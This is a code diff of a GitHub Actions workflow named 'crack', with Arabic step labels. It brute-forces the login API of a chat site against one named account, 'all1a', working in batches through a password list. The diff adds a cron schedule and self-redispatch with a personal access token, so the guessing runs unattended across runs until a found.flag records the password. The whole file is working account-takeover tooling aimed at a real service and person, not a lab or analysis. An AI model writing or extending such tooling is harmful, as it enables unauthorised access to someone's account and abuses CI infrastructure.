@@ -2,14 +2,13 @@ name: crack
 on:
   workflow_dispatch:
     inputs:
-      offset:
-        description: "ابدأ من السطر"
-        default: "0"
-      force:
-        description: "تشغيل رغم وجود found.flag"
+      reset:
+        description: "تصفير العداد"
         type: choice
         options: ["false", "true"]
         default: "false"
+  schedule:
+    - cron: "41 */3 * * *"
 permissions:
   contents: write
   actions: write
@@ -24,77 +23,74 @@ env:
   TOPIC: "alaa-all1a-9f3k2"
   API: "https://anonim.chat/api/1.2/users/login?cookie"
   USER: "all1a"
+  GH: ${{ github.repository }}
+  PAT: ${{ secrets.PAT }}
 jobs:
   run:
     runs-on: ubuntu-latest
     timeout-minutes: 350
     steps:
       - uses: actions/checkout@v5
-      - name: فحص الحالة
-        id: chk
+      - name: الحالة
+        id: st
         run: |
-          rm -rf found.lock
-          echo "force=${{ inputs.force }} | offset=${{ inputs.offset }}"
           if [ -s found.flag ]; then
-            echo "found.flag موجود وفيه: $(cat found.flag)"
-            if [ "${{ inputs.force }}" = "true" ]; then
-              rm -f found.flag
-              echo "حُذف found.flag"
-            else
-              echo "stop=1" >> $GITHUB_OUTPUT
-            fi
-          else
-            echo "لا يوجد found.flag"
+            echo "stop=1" >> $GITHUB_OUTPUT
+            echo "موجودة مسبقًا: $(cat found.flag)"
+            exit 0
           fi
+          if [ "${{ inputs.reset }}" = "true" ]; then echo 0 > offset.txt; fi
+          [ -f offset.txt ] || echo 0 > offset.txt
+          echo "offset=$(cat offset.txt)" >> $GITHUB_OUTPUT
       - name: فحص الفلتر
-        if: steps.chk.outputs.stop != '1'
+        if: steps.st.outputs.stop != '1'
         run: |
           body=$(curl -s -m 20 -X POST -H 'X-Requested-With: XMLHttpRequest' \
-            --data-urlencode "username-or-email=all1a" \
+            --data-urlencode "username-or-email=$USER" \
             --data-urlencode "password=zzq_9137_no_such_pw" "$API")
-          printf '%s' "$body" > sample.txt
-          echo "$body" | head -c 400
-          echo
-          if [ -z "$body" ]; then echo "الرد فارغ"; exit 1; fi
+          echo "$body" | head -c 400; echo
+          [ -z "$body" ] && { echo "الرد فارغ"; exit 1; }
           if printf '%s' "$body" | tr -d ' \n\r\t' | grep -q '"success":true'; then
             echo "الفلتر يطابق ردًا خاطئًا"; exit 1
           fi
           echo "الفلتر سليم"
       - name: تجهيز الدفعة
-        if: steps.chk.outputs.stop != '1'
-        run: python3 prep.py "${{ inputs.offset }}" "$CHUNK"
+        if: steps.st.outputs.stop != '1'
+        run: python3 prep.py "${{ steps.st.outputs.offset }}" "$CHUNK"
       - name: التجريب
-        if: steps.chk.outputs.stop != '1'
+        if: steps.st.outputs.stop != '1'
         run: |
           pip install requests --quiet
           python3 hunt.py
       - name: حفظ الحالة
         if: always()
         run: |
+          [ -s found.flag ] && echo "إصابة: $(cat found.flag)"
+          adv=$(cat advance.txt 2>/dev/null || echo 0)
+          cur=$(cat offset.txt 2>/dev/null || echo 0)
+          echo $(( cur + adv )) > offset.txt
           git config user.name bot
           git config user.email bot@local
-          [ -s found.flag ] && git add found.flag
-          [ -f total.txt ] && git add total.txt
-          [ -f sample.txt ] && git add sample.txt
-          [ -f done.txt ] && git add done.txt
-          [ -f advance.txt ] && git add advance.txt
-          if git diff --cached --quiet; then
-            echo "لا تغييرات"
-          else
-            git commit -m "offset ${{ inputs.offset }}"
-            git pull --rebase || true
-            git push || true
+          for f in found.flag offset.txt total.txt advance.txt; do
+            if [ -f "$f" ]; then git add "$f"; fi
+          done
+          if git diff --cached --quiet; then echo "لا تغييرات"; exit 0; fi
+          git commit -m "advance to $(cat offset.txt)"
+          git pull --rebase || true
+          if ! git push; then
+            echo "فشل الدفع — تأكد من Workflow permissions = Read and write"; exit 1
           fi
       - name: الدفعة التالية
-        if: steps.chk.outputs.stop != '1'
+        if: steps.st.outputs.stop != '1'
         run: |
           if [ -s found.flag ]; then echo "تم الإيجاد: $(cat found.flag)"; exit 0; fi
           total=$(cat total.txt)
-          adv=$(cat advance.txt 2>/dev/null || echo 0)
-          next=$(( ${{ inputs.offset }} + adv ))
+          next=$(( ${{ steps.st.outputs.offset }} + $(cat advance.txt) ))
           if [ "$next" -ge "$total" ]; then echo "انتهت القائمة"; exit 0; fi
-          curl -s -X POST -H "Authorization: token ${{ github.token }}" \
+          code=$(curl -s -o /tmp/r -w '%{http_code}' -X POST \
+            -H "Authorization: Bearer ${{ secrets.PAT || github.token }}" \
             -H "Accept: application/vnd.github+json" \
-            https://api.github.com/repos/${{ github.repository }}/actions/workflows/crack.yml/dispatches \
-            -d "{\"ref\":\"main\",\"inputs\":{\"offset\":\"$next\",\"force\":\"false\"}}"
-          echo "الدفعة التالية من: $next"
+            "https://api.github.com/repos/${{ github.repository }}/actions/workflows/crack.yml/dispatches" \
+            -d "{\"ref\":\"main\",\"inputs\":{\"reset\":\"false\"}}")
+          echo "HTTP: $code"; cat /tmp/r
+          [ "$code" = "204" ] || echo "الإرسال لم ينجح — سيأتي الدور من الجدولة"
